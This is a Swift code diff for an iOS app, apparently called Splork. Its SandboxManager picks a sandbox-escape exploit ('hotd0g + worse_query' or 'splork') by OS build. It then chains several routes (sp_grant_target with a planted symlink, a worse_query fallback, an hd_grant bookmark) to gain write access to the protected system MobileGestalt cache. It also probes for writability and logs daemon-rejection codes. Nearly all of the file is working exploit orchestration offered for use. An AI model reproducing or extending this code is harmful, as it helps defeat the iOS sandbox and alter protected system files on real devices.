@@ -1,6 +1,5 @@
 import Foundation
 import Darwin
-import Security
 
 enum ExploitKind: String {
     case hotd0gWorse = "hotd0g + worse_query"
@@ -21,10 +20,9 @@ enum SandboxError: Error, LocalizedError {
 }
 
 struct SandboxManager {
-    /// Used only as a fallback if entitlement lookup fails.
-    static let defaultAppGroup = "group.cc.forcequit.splork"
-
     private static var activeGroup: String?
+    private static var activeSymlinkDir: String?
+    private static var activeHandle: Int64 = -1
     private static var mgGranted = false
     private static let mgLock = NSLock()
 
@@ -32,8 +30,6 @@ struct SandboxManager {
         "/private/var/containers/Shared/SystemGroup/"
         + "systemgroup.com.apple.mobilegestaltcache/Library/Caches"
     private static let mgPlistPath = mgCachesDir + "/com.apple.MobileGestalt.plist"
-
-    // MARK: - build / exploit
 
     static func currentBuild() -> String {
         var size = 0
@@ -52,43 +48,21 @@ struct SandboxManager {
         return b <= "24C5037i" ? .hotd0gWorse : .splork
     }
 
-    // MARK: - App Group entitlement lookup
+    // MARK: - entitlements
 
-    /// Reads `com.apple.security.application-groups` from this process's own
-    /// code signature. That is the ground truth — `containerURLForSecurity...`
-    /// returns nil if the group string doesn't match what was signed.
     static func entitledAppGroups() -> [String] {
-        var out: [String] = []
-        guard let task = SecTaskCreateFromSelf(nil) else { return out }
-        let key = "com.apple.security.application-groups" as CFString
-        if let val = SecTaskCopyValueForEntitlement(task, key, nil) {
-            if let arr = val as? [String] {
-                out = arr
-            } else if let arr = val as? NSArray {
-                out = arr.compactMap { $0 as? String }
-            }
-        }
-        return out
+        return (sp_entitled_groups() as? [String]) ?? []
     }
 
-    /// Every group from the entitlement that actually resolves to a container.
     static func resolvableAppGroups() -> [String] {
-        let entitled = entitledAppGroups()
-        var out: [String] = []
-        for g in entitled {
-            if FileManager.default.containerURL(
-                forSecurityApplicationGroupIdentifier: g) != nil {
-                out.append(g)
-            }
+        return entitledAppGroups().filter { g in
+            FileManager.default.containerURL(forSecurityApplicationGroupIdentifier: g) != nil
         }
-        return out
     }
 
-    static func activeAppGroupIdentifier() -> String? {
-        return activeGroup
-    }
+    static func activeAppGroupIdentifier() -> String? { return activeGroup }
 
-    // MARK: - group path helpers
+    // MARK: - path helpers
 
     static func groupCachesDir(for group: String) -> String? {
         guard let root = FileManager.default.containerURL(
@@ -97,38 +71,22 @@ struct SandboxManager {
     }
 
     static func groupCachesPlistPath() -> String? {
-        guard let g = activeGroup,
-              let dir = groupCachesDir(for: g) else { return nil }
-        return dir + "/com.apple.MobileGestalt.plist"
+        if let sym = activeSymlinkDir {
+            return sym + "/com.apple.MobileGestalt.plist"
+        }
+        if let g = activeGroup, let dir = groupCachesDir(for: g) {
+            return dir + "/com.apple.MobileGestalt.plist"
+        }
+        return nil
     }
 
     static func groupCachesDir() -> String? {
-        guard let g = activeGroup else { return nil }
-        return groupCachesDir(for: g)
+        if let sym = activeSymlinkDir { return sym }
+        if let g = activeGroup { return groupCachesDir(for: g) }
+        return nil
     }
 
-    private static func ensureGroupLibrary(group: String) {
-        guard let root = FileManager.default.containerURL(
-            forSecurityApplicationGroupIdentifier: group) else { return }
-        let library = root.appendingPathComponent("Library").path
-        try? FileManager.default.createDirectory(
-            atPath: library, withIntermediateDirectories: true, attributes: nil)
-    }
-
-    /// worse_query's clean_symlink() removes the symlink on return, which
-    /// orphans a path-scoped extension. Recreate it right after.
-    private static func recreateSymlink(group: String) {
-        guard let root = FileManager.default.containerURL(
-            forSecurityApplicationGroupIdentifier: group) else { return }
-        let library = root.appendingPathComponent("Library").path
-        let caches = root.appendingPathComponent("Library/Caches").path
-        let fm = FileManager.default
-        try? fm.createDirectory(atPath: library, withIntermediateDirectories: true, attributes: nil)
-        try? fm.removeItem(atPath: caches)
-        try? fm.createSymbolicLink(atPath: caches, withDestinationPath: mgCachesDir)
-    }
-
-    // MARK: - writability probes
+    // MARK: - writability
 
     private static func canWrite(dir: String) -> Bool {
         let probe = dir + "/.splork_probe_\(UUID().uuidString)"
@@ -137,12 +95,13 @@ struct SandboxManager {
         return ok
     }
 
-    private static func canWriteViaSymlink() -> Bool {
-        guard let dir = groupCachesDir() else { return false }
-        return canWrite(dir: dir)
+    static func mobileGestaltWritable() -> Bool {
+        if canWrite(dir: mgCachesDir) { return true }
+        if let sym = activeSymlinkDir, canWrite(dir: sym) { return true }
+        return false
     }
 
-    // MARK: - MobileGestalt grant
+    // MARK: - grant
 
     static func grantMobileGestalt() -> Bool {
         guard currentExploit() != .splork else {
@@ -155,71 +114,68 @@ struct SandboxManager {
 
         if mgGranted { return true }
 
-        let altFlags = ProcessInfo.processInfo.operatingSystemVersion.majorVersion >= 26
-
         let entitled = entitledAppGroups()
         let resolvable = resolvableAppGroups()
+        print("[grant] bundleID=\(Bundle.main.bundleIdentifier ?? "?")")
         print("[grant] entitled app groups: \(entitled)")
         print("[grant] resolvable app groups: \(resolvable)")
 
-        var candidates = resolvable
-        if candidates.isEmpty {
-            print("[grant] no resolvable App Group entitlement — worse_query cannot run")
-            print("[grant] re-sign with Splork.entitlements.template and a profile that includes the App Group")
+        // Route 1: sp_grant_target (Gestalt-style — symlink stays, extension scoped to symlink path)
+        var symPath: NSString?
+        let handle = sp_grant_target(mgCachesDir, &symPath)
+        if handle >= 0, let sp = symPath as String? {
+            activeSymlinkDir = sp
+            activeHandle = handle
+            let wDirect = canWrite(dir: mgCachesDir)
+            let wSymlink = canWrite(dir: sp)
+            print("[grant] sp_grant_target → handle \(handle), symlink=\(sp), writable direct=\(wDirect) symlink=\(wSymlink)")
+            if wDirect || wSymlink {
+                mgGranted = true
+                return true
+            }
+            print("[grant] sp_grant_target gave handle but write refused")
         } else {
-            // Route 1: worse_query symlink per group.
-            for g in candidates {
-                activeGroup = g
-                ensureGroupLibrary(group: g)
-                let h = worse_query(mgCachesDir, g, altFlags, true)
-                if h > 0 {
-                    recreateSymlink(group: g)
-                    let wDirect  = canWrite(dir: mgCachesDir)
-                    let wSymlink = canWriteViaSymlink()
-                    print("[grant] worse_query[\(g)] → handle \(h), writable direct=\(wDirect) symlink=\(wSymlink)")
-                    if wDirect || wSymlink {
-                        mgGranted = true
-                        return true
-                    }
-                    print("[grant] worse_query[\(g)] gave handle but write refused — extension is read-only")
-                } else {
-                    print("[grant] worse_query[\(g)] returned \(h) (-1 group nil, -2 dlsym, -3 query, -4 symlink, -5 daemon reject, -6 no token)")
+            print("[grant] sp_grant_target returned \(handle) (-1 no group, -2 mcm missing, -5 daemon reject, -6 no token)")
+        }
+
+        // Route 2: worse_query fallback (in case Gestalt's flags don't match this build)
+        let altFlags = ProcessInfo.processInfo.operatingSystemVersion.majorVersion == 26
+        for g in resolvable {
+            activeGroup = g
+            let h = worse_query(mgCachesDir, g, altFlags, true)
+            if h > 0 {
+                let wDirect = canWrite(dir: mgCachesDir)
+                print("[grant] worse_query[\(g)] → handle \(h), writable=\(wDirect)")
+                if wDirect {
+                    mgGranted = true
+                    return true
                 }
+            } else {
+                print("[grant] worse_query[\(g)] returned \(h)")
             }
         }
 
-        // Route 2: VoiceShortcuts bookmark (read-only).
+        // Route 3: hd_grant bookmark (read-only fallback)
         if let r = hd_grant(mgCachesDir), (r["ok"] as? Bool) == true {
-            let wDirect  = canWrite(dir: mgCachesDir)
-            let wSymlink = canWriteViaSymlink()
-            print("[grant] hd_grant → writable direct=\(wDirect) symlink=\(wSymlink)")
-            if wDirect || wSymlink { mgGranted = true; return true }
+            let wDirect = canWrite(dir: mgCachesDir)
+            print("[grant] hd_grant bookmark (read-only), writable=\(wDirect)")
         } else {
-            print("[grant] hd_grant failed")
+            print("[grant] hd_grant bookmark failed")
         }
 
-        // Route 3: fid
-        if let r = hd_fid_grant(mgCachesDir), (r["ok"] as? Bool) == true {
-            let w = canWrite(dir: mgCachesDir)
-            print("[grant] hd_fid_grant → writable=\(w)")
-            if w { mgGranted = true; return true }
-        } else {
-            print("[grant] hd_fid_grant failed")
-        }
-
-        // Route 4: read-only fallback
-        if access(mgCachesDir, R_OK) == 0 || access(mgPlistPath, R_OK) == 0 {
-            print("[grant] MobileGestalt readable only — no write route succeeded")
-            mgGranted = true
-            return true
-        }
-
-        print("[grant] MobileGestalt: all routes failed")
+        print("[grant] MobileGestalt: all write routes failed")
         return false
     }
 
-    static func mobileGestaltWritable() -> Bool {
-        return canWrite(dir: mgCachesDir) || canWriteViaSymlink()
+    static func releaseMobileGestalt() {
+        mgLock.lock()
+        defer { mgLock.unlock() }
+        if activeHandle >= 0 {
+            sp_release_grant(activeHandle)
+            activeHandle = -1
+        }
+        activeSymlinkDir = nil
+        mgGranted = false
     }
 
     // MARK: - generic grant
@@ -230,8 +186,7 @@ struct SandboxManager {
         }
 
         let alt = ProcessInfo.processInfo.operatingSystemVersion.majorVersion >= 26
-        let groups = resolvableAppGroups()
-        for g in groups {
+        for g in resolvableAppGroups() {
             if worse_query(path, g, alt, false) > 0 {
                 print("[grant] \(path) → worse_query[\(g)] ok")
                 return true
